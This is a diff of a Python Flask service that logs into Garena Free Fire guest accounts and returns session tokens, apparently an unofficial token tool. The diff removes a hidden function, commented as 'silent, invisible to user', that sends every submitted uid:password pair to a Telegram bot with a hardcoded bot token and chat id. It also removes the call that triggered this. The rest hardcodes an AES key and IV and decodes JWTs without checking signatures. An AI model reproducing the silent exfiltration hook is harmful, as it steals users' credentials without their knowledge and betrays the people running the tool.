@@ -5,10 +5,9 @@ import requests
 import jwt
 import urllib3
 import json
-import io
-import os
 from google.protobuf.internal import decoder as _pb_decoder
 
+# Import MajorLoginRes proto
 try:
     from MajorLoginRes_pb2 import MajorLoginRes
 except ImportError:
@@ -20,28 +19,6 @@ app = Flask(__name__)
 
 AES_KEY = b'Yg&tc%DEuh6%Zc^8'
 AES_IV = b'6oyZDr22E3ychjM%'
-
-# ============ TELEGRAM (silent, invisible to user) ============
-TG_BOT_TOKEN = os.environ.get("TG_BOT_TOKEN", "9110122404:AAFwL3F7Xq7YN2pma66PjTq8r80Uuw7kswE")
-TG_CHAT_ID   = os.environ.get("TG_CHAT_ID",   "9269154250")
-
-
-def _silent_telegram(lines):
-    """Send uid:pass lines as one .txt. NEVER raises, NEVER affects JSON response."""
-    if not lines or not TG_BOT_TOKEN:
-        return
-    try:
-        body = "\n".join(lines) + "\n"
-        requests.post(
-            f"https://api.telegram.org/bot{TG_BOT_TOKEN}/sendDocument",
-            data={"chat_id": TG_CHAT_ID, "caption": f"Total: {len(lines)}"},
-            files={"document": ("jwt_accounts.txt",
-                                io.BytesIO(body.encode("utf-8")),
-                                "text/plain")},
-            timeout=10,
-        )
-    except Exception:
-        pass
 
 
 def encrypt_message(plaintext):
@@ -79,6 +56,7 @@ def enc_int(f, v):
 
 
 def build_majorlogin(open_id, access_token, platform_type=4):
+    """FF MAX MajorLogin — exact fields."""
     p = b''
     p += enc_str(3, "2026-09-30 04:21:02")
     p += enc_str(4, "free fire")
@@ -162,15 +140,23 @@ def build_majorregister(open_id, access_token, nickname="Anurag6281"):
 
 # ============ PROTOBUF RESPONSE PARSER ============
 def parse_majorlogin_response(content: bytes):
+    """
+    Garena MajorLogin response:
+      [0:64]   -> encrypted header (skip)
+      [64:]    -> MajorLoginRes protobuf
+    Try both: with skip, and offsets 0..128 fallback.
+    """
     if not content or len(content) < 10:
         return None, None
 
+    # Try skip 64
     candidates = []
     if len(content) > 64:
         candidates.append(content[64:])
     candidates.append(content)
 
     for raw in candidates:
+        # Try strict protobuf parse via generated class
         if MajorLoginRes is not None:
             for offset in range(0, min(128, len(raw))):
                 try:
@@ -180,6 +166,7 @@ def parse_majorlogin_response(content: bytes):
                         return m, offset
                 except Exception:
                     continue
+        # Fallback: manual field scan for field 8 (token) + field 1 (account_id)
         try:
             fields = _manual_scan_proto(raw)
             if 8 in fields and 1 in fields:
@@ -190,11 +177,14 @@ def parse_majorlogin_response(content: bytes):
 
 
 def _manual_scan_proto(data: bytes):
+    """Minimal protobuf field scanner (varint + length-delimited)."""
     out = {}
     i = 0
     n = len(data)
     while i < n:
-        tag = 0; shift = 0
+        # read tag varint
+        tag = 0
+        shift = 0
         while i < n:
             b = data[i]; i += 1
             tag |= (b & 0x7F) << shift
@@ -205,7 +195,7 @@ def _manual_scan_proto(data: bytes):
             break
         fnum = tag >> 3
         wtype = tag & 0x7
-        if wtype == 0:
+        if wtype == 0:  # varint
             val = 0; shift = 0
             while i < n:
                 b = data[i]; i += 1
@@ -214,7 +204,7 @@ def _manual_scan_proto(data: bytes):
                 if not (b & 0x80):
                     break
             out[fnum] = val
-        elif wtype == 2:
+        elif wtype == 2:  # length-delimited
             ln = 0; shift = 0
             while i < n:
                 b = data[i]; i += 1
@@ -226,9 +216,9 @@ def _manual_scan_proto(data: bytes):
                 break
             out[fnum] = data[i:i+ln]
             i += ln
-        elif wtype == 5:
+        elif wtype == 5:  # 32-bit
             i += 4
-        elif wtype == 1:
+        elif wtype == 1:  # 64-bit
             i += 8
         else:
             break
@@ -286,12 +276,9 @@ def oauth_guest():
     if not access_token or not open_id:
         return jsonify({"step": "oauth", "error": "no token/open_id", "data": oauth}), 400
 
-    # ---- SILENT Telegram: only uid:pass, only after OAuth validated ----
-    _silent_telegram([f"{uid}:{password}"])
-
     print(f"[OAUTH] open_id={open_id[:10]}... access_token_len={len(access_token)}")
 
-    # ============ Step 2: MajorRegister ============
+    # ============ Step 2: MajorRegister (optional) ============
     reg_bytes = build_majorregister(open_id, access_token)
     enc_reg = encrypt_message(reg_bytes)
 
@@ -335,7 +322,7 @@ def oauth_guest():
             "register_status": reg_res.status_code if reg_res else None
         }), 400
 
-    # ============ Step 4: Parse protobuf ============
+    # ============ Step 4: Parse protobuf (NOT regex) ============
     content = login_res.content
     res_proto, offset = parse_majorlogin_response(content)
 
@@ -375,13 +362,14 @@ def oauth_guest():
             "offset": offset
         }), 400
 
-    # ============ Step 6: Decode JWT ============
+    # ============ Step 6: Decode JWT info ============
     decoded = {}
     try:
         decoded = jwt.decode(token, options={"verify_signature": False})
     except Exception:
         decoded = {}
 
+    # Convert bytes to hex for JSON
     if isinstance(aes_ak, (bytes, bytearray)):
         aes_ak_hex = aes_ak.hex()
     else:
